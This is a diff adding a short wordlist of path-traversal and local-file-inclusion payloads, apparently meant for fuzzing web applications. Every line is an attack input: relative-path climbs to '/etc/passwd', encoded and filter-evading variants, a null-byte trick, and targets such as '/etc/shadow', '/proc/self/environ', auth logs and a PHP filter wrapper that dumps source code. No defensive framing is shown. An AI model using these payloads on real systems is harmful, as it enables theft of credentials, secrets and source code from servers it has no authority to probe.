@@ -1,0 +1,15 @@
+/etc/passwd
+../etc/passwd
+../../etc/passwd
+../../../etc/passwd
+../../../../etc/passwd
+../../../../../etc/passwd
+../../../../../../etc/passwd
+....//....//....//etc/passwd
+..%2f..%2f..%2fetc%2fpasswd
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/etc/passwd%00
+../../../../etc/shadow
+/proc/self/environ
+/var/log/auth.log
+php://filter/convert.base64-encode/resource=index.php
